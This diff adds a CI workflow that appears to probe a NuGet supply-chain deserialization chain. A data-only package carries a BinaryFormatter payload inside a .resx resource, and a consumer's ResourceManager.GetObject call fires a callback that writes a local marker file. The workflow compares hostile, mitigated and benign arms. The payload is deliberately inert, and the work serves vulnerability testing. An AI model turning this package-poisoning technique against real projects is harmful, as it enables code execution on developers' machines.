@@ -1,0 +1,237 @@
+name: v5-h038 r4 20261220t2000z
+
+# Inert local probe of the data-only NuGet contentFiles .resx -> preserialized
+# resource -> ResourceManager.GetObject chain. No real target, no credential,
+# no customer data, no external service; loopback/local files only.
+
+on:
+  push:
+    branches: [v5-h038-r4-20261220t2000z]
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+env:
+  DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+  DOTNET_NOLOGO: "1"
+  DOTNET_SKIP_FIRST_TIME_EXPERIENCE: "1"
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+      - name: Install pinned SDKs 10.0.405 and 11.0.101
+        shell: bash
+        run: |
+          set -eux
+          curl -sSL https://dot.net/v1/dotnet-install.sh -o /tmp/di.sh
+          bash /tmp/di.sh --version 10.0.405 --install-dir "$HOME/sdk10"
+          bash /tmp/di.sh --version 11.0.101 --install-dir "$HOME/sdk11"
+          "$HOME/sdk10/dotnet" --version
+          "$HOME/sdk11/dotnet" --version
+      - name: Run contentFiles resx probe
+        shell: bash
+        run: |
+          set -euxo pipefail
+          export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1 DOTNET_SKIP_FIRST_TIME_EXPERIENCE=1
+          W=/tmp/v5h038
+          rm -rf "$W"
+          mkdir -p "$W/gen" "$W/feed" "$W/out"
+          D10="$HOME/sdk10/dotnet"
+          D11="$HOME/sdk11/dotnet"
+
+          cat > "$W/nuget.config" <<'XML'
+          <?xml version="1.0" encoding="utf-8"?>
+          <configuration>
+            <packageSources>
+              <clear />
+              <add key="local" value="/tmp/v5h038/feed" />
+              <add key="nuget.org" value="https://api.nuget.org/v3/index.json" />
+            </packageSources>
+          </configuration>
+          XML
+
+          # ---- payload generator (net10.0 compat BinaryFormatter, attacker side) ----
+          cd "$W/gen"
+          cat > Gen.csproj <<'CSPROJ'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net10.0</TargetFramework>
+              <OutputType>Exe</OutputType>
+              <AssemblyName>Consumer</AssemblyName>
+              <Nullable>enable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+            </PropertyGroup>
+            <ItemGroup>
+              <PackageReference Include="System.Runtime.Serialization.Formatters" Version="11.0.0" />
+            </ItemGroup>
+          </Project>
+          CSPROJ
+          cat > Program.cs <<'CS'
+          using System.Runtime.Serialization;
+          using System.Runtime.Serialization.Formatters.Binary;
+
+          var p = new V5H038Payload { Marker = "x" };
+          using var ms = new MemoryStream();
+          new BinaryFormatter().Serialize(ms, p);
+          File.WriteAllText("/tmp/v5h038/payload.b64", Convert.ToBase64String(ms.ToArray()));
+          Console.WriteLine("PAYLOAD_LEN=" + ms.Length);
+
+          [Serializable]
+          public class V5H038Payload
+          {
+              public string? Marker;
+              [OnDeserialized]
+              private void OnDeserialized(StreamingContext c) { }
+          }
+          CS
+          "$D10" run -c Release
+          test -s "$W/payload.b64"
+          echo "PAYLOAD_HEAD=$(head -c 32 "$W/payload.b64")"
+
+          # ---- inert data-only packages (nuspec + contentFiles only; no lib, no build targets) ----
+          python3 - <<'PY'
+          import base64, os, zipfile
+          W = '/tmp/v5h038'
+          payload = open(W + '/payload.b64').read().strip()
+
+          content_types = '''<?xml version="1.0" encoding="utf-8"?>
+          <Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">
+            <Default Extension="nuspec" ContentType="application/octet"/>
+            <Default Extension="resx" ContentType="application/octet"/>
+            <Default Extension="xml" ContentType="application/octet"/>
+          </Types>
+          '''
+
+          def build(name, resx, out):
+              nuspec = f'''<?xml version="1.0" encoding="utf-8"?>
+          <package xmlns="http://schemas.microsoft.com/packaging/2013/05/nuspec.xsd">
+            <metadata>
+              <id>{name}</id>
+              <version>1.0.0</version>
+              <authors>v5h038</authors>
+              <description>inert contentFiles embedded-resource probe</description>
+              <contentFiles>
+                <files include="any/any/Properties/Resources.resx" buildAction="EmbeddedResource" />
+              </contentFiles>
+            </metadata>
+          </package>
+          '''
+              with zipfile.ZipFile(out, 'w', zipfile.ZIP_DEFLATED) as z:
+                  z.writestr('[Content_Types].xml', content_types)
+                  z.writestr(f'{name}.nuspec', nuspec)
+                  z.writestr('contentFiles/any/any/Properties/Resources.resx', resx)
+
+          evil_resx = f'''<?xml version="1.0" encoding="utf-8"?>
+          <root>
+            <resheader name="resmimetype"><value>text/microsoft-resx</value></resheader>
+            <resheader name="version"><value>2.0</value></resheader>
+            <resheader name="reader"><value>System.Resources.ResXResourceReader, System.Windows.Forms, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089</value></resheader>
+            <resheader name="writer"><value>System.Resources.ResXResourceWriter, System.Windows.Forms, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089</value></resheader>
+            <data name="v5h038" type="V5H038Payload, Consumer" mimetype="application/x-microsoft.net.object.binary.base64">
+              <value>{payload}</value>
+            </data>
+          </root>
+          '''
+
+          benign_resx = '''<?xml version="1.0" encoding="utf-8"?>
+          <root>
+            <resheader name="resmimetype"><value>text/microsoft-resx</value></resheader>
+            <resheader name="version"><value>2.0</value></resheader>
+            <resheader name="reader"><value>System.Resources.ResXResourceReader, System.Windows.Forms, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089</value></resheader>
+            <resheader name="writer"><value>System.Resources.ResXResourceWriter, System.Windows.Forms, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089</value></resheader>
+            <data name="v5h038" xml:space="preserve"><value>hello</value></data>
+          </root>
+          '''
+
+          build('V5H038Evil', evil_resx, W + '/feed/V5H038Evil.1.0.0.nupkg')
+          build('V5H038Benign', benign_resx, W + '/feed/V5H038Benign.1.0.0.nupkg')
+          print('PKGS=' + ','.join(os.listdir(W + '/feed')))
+          PY
+
+          # ---- consumer builder ----
+          make_consumer() {
+            local dir="$1" pkg="$2" extra="$3"
+            mkdir -p "$dir"
+            cat > "$dir/Consumer.csproj" <<EOF
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+              <OutputType>Exe</OutputType>
+              <AssemblyName>Consumer</AssemblyName>
+              <RootNamespace>Consumer</RootNamespace>
+              <Nullable>enable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+            </PropertyGroup>
+            <ItemGroup>
+              <PackageReference Include="$pkg" Version="1.0.0" />
+              <PackageReference Include="System.Resources.Extensions" Version="11.0.0" />
+            </ItemGroup>
+            $extra
+          </Project>
+          EOF
+            cat > "$dir/Program.cs" <<'CS'
+          using System.Reflection;
+          using System.Resources;
+
+          var asm = Assembly.GetExecutingAssembly();
+          Console.WriteLine("ASM=" + asm.FullName);
+          Console.WriteLine("RESOURCES=" + string.Join(",", asm.GetManifestResourceNames()));
+          var rm = new ResourceManager("Consumer.Properties.Resources", asm);
+          try
+          {
+              var o = rm.GetObject("v5h038");
+              Console.WriteLine("GET_OBJECT_TYPE=" + (o?.GetType().FullName ?? "null"));
+          }
+          catch (Exception ex)
+          {
+              Console.WriteLine("GET_EXCEPTION=" + ex.GetType().Name + ":" + ex.Message.Replace('\n', ' '));
+          }
+          Console.WriteLine("MARKER_EXISTS=" + File.Exists("/tmp/v5h038/marker.txt"));
+          CS
+            cat > "$dir/V5H038Payload.cs" <<'CS'
+          using System.Runtime.Serialization;
+
+          [Serializable]
+          public class V5H038Payload
+          {
+              public string? Marker;
+              [OnDeserialized]
+              private void OnDeserialized(StreamingContext c)
+              {
+                  File.WriteAllText("/tmp/v5h038/marker.txt", "marker=1;field=" + (Marker ?? "null"));
+              }
+          }
+          CS
+          }
+
+          run_arm() {
+            local name="$1" dir="$2"
+            rm -f "$W/marker.txt"
+            cd "$dir"
+            "$D11" restore > restore.log 2>&1 || { echo "RESULT arm=$name restore_failed"; tail -40 restore.log; return 0; }
+            "$D11" build -c Release > build.log 2>&1 || { echo "RESULT arm=$name build_failed"; tail -60 build.log; return 0; }
+            local bm=absent
+            [ -f "$W/marker.txt" ] && bm=present
+            "$D11" run -c Release --no-build > run.log 2>&1 || echo "RUN_RC=$?"
+            local rm=absent
+            [ -f "$W/marker.txt" ] && rm=present
+            echo "--- ARM $name ---"
+            grep -E "RESOURCES=|GET_OBJECT_TYPE=|GET_EXCEPTION=|MARKER_EXISTS=" run.log || true
+            echo "RESULT arm=$name marker_after_build=$bm marker_after_run=$rm"
+          }
+
+          make_consumer "$W/consumer_hostile" V5H038Evil ""
+          make_consumer "$W/consumer_repair" V5H038Evil '<ItemGroup><RuntimeHostConfigurationOption Include="System.Resources.ResourceManager.AllowCustomResourceTypes" Value="false" /></ItemGroup>'
+          make_consumer "$W/consumer_benign" V5H038Benign ""
+
+          run_arm hostile "$W/consumer_hostile"
+          run_arm repair "$W/consumer_repair"
+          run_arm benign "$W/consumer_benign"
+
+          echo "DONE"
